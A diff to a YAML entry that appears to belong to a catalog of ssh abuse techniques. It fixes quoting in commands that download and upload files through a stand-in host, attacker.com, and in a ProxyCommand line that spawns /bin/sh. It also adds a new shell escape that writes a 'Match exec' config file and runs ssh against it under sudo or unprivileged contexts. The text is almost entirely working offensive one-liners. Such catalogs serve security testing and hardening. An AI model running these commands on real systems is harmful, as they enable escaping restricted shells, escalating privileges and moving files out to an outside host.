@@ -2,7 +2,7 @@
 functions:
   download:
   - code: |-
-      ssh user@attacker.com 'cat /path/to/input-file"
+      ssh user@attacker.com 'cat /path/to/input-file'
     contexts:
       sudo:
       suid:
@@ -27,7 +27,7 @@ functions:
       suid:
       unprivileged:
   - code: |-
-      ssh -o ProxyCommand=';/bin/sh 0<&2 1>&2' x
+      ssh -o 'ProxyCommand=;/bin/sh 0<&2 1>&2' x
     contexts:
       sudo:
       unprivileged:
@@ -38,9 +38,17 @@ functions:
     contexts:
       sudo:
       unprivileged:
+  - code: |-
+      echo 'Match exec "/bin/sh 0<&2 1>&2"' >/path/to/temp-file
+      ssh -F /path/to/temp-file x
+    comment: |-
+      The default `~/.ssh/config` location can also be used, in that case no `-F` option is needed.
+    contexts:
+      sudo:
+      unprivileged:
   upload:
   - code: |-
-      echo DATA | ssh user@attacker.com 'cat >/path/to/output-file"
+      echo DATA | ssh user@attacker.com 'cat >/path/to/output-file'
     contexts:
       sudo:
       suid:
